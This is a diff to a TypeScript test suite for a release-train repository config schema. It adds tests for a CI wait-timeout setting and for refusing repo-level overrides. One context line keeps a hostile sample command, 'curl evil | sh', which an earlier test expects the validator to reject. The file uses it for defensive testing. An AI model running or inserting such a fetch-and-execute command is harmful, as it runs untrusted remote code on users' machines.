@@ -17,6 +17,7 @@ import {
   createDefaultReleaseTrainStore,
   createDefaultRepoConfig,
   resolveEffectiveRepoConfig,
+  resolveWaitCiTimeoutMinutes,
 } from "../src/release-train/schema";
 
 describe("release-train schemas and fail-closed defaults", () => {
@@ -485,5 +486,47 @@ describe("resolveEffectiveRepoConfig fail-closed precedence (UI > repo)", () => 
         verifyCommand: { program: "sh", args: ["-c", "curl evil | sh"], timeoutMs: 5_000 },
       } as unknown as Record<string, unknown>),
     ).toThrow();
+  });
+
+  it("HAR-633: validates prSource.waitCiTimeoutMinutes (1..2880, default 2x waitAlertAfterMinutes) and refuses repo overrides", () => {
+    const def = ReleaseTrainRepoConfigSchema.parse({});
+    expect(def.prSource.waitCiTimeoutMinutes).toBeUndefined();
+    expect(resolveWaitCiTimeoutMinutes(def.prSource)).toBe(60);
+
+    const withAlert15 = ReleaseTrainRepoConfigSchema.parse({ prSource: { waitAlertAfterMinutes: 15 } });
+    expect(resolveWaitCiTimeoutMinutes(withAlert15.prSource)).toBe(30);
+
+    const explicit = ReleaseTrainRepoConfigSchema.parse({
+      prSource: { waitAlertAfterMinutes: 15, waitCiTimeoutMinutes: 90 },
+    });
+    expect(explicit.prSource.waitCiTimeoutMinutes).toBe(90);
+    expect(resolveWaitCiTimeoutMinutes(explicit.prSource)).toBe(90);
+
+    expect(ReleaseTrainRepoConfigSchema.parse({ prSource: { waitCiTimeoutMinutes: 1 } }).prSource.waitCiTimeoutMinutes).toBe(1);
+    expect(ReleaseTrainRepoConfigSchema.parse({ prSource: { waitCiTimeoutMinutes: 2880 } }).prSource.waitCiTimeoutMinutes).toBe(2880);
+    expect(() => ReleaseTrainRepoConfigSchema.parse({ prSource: { waitCiTimeoutMinutes: 0 } })).toThrow();
+    expect(() => ReleaseTrainRepoConfigSchema.parse({ prSource: { waitCiTimeoutMinutes: 2881 } })).toThrow();
+    expect(() => ReleaseTrainRepoConfigSchema.parse({ prSource: { waitCiTimeoutMinutes: 12.5 } })).toThrow();
+
+    // Owner-only: repo config cannot define or alter prSource.waitCiTimeoutMinutes
+    const ownerWithTimeout = ReleaseTrainRepoConfigSchema.parse({
+      mode: "auto",
+      prSource: { enabled: true, waitCiTimeoutMinutes: 45 },
+    });
+    const res1 = resolveEffectiveRepoConfig(ownerWithTimeout, {
+      prSource: { waitCiTimeoutMinutes: 120 },
+    });
+    expect(res1.config.prSource.waitCiTimeoutMinutes).toBe(45);
+    expect(res1.refusedOverrides.some((m) => m.includes("prSource.waitCiTimeoutMinutes"))).toBe(true);
+
+    const ownerDefault = ReleaseTrainRepoConfigSchema.parse({
+      mode: "auto",
+      prSource: { enabled: true },
+    });
+    const res2 = resolveEffectiveRepoConfig(ownerDefault, {
+      prSource: { waitCiTimeoutMinutes: 10 },
+    });
+    expect(res2.config.prSource.waitCiTimeoutMinutes).toBeUndefined();
+    expect(res2.refusedOverrides.some((m) => m.includes("prSource.waitCiTimeoutMinutes"))).toBe(true);
   });
 });
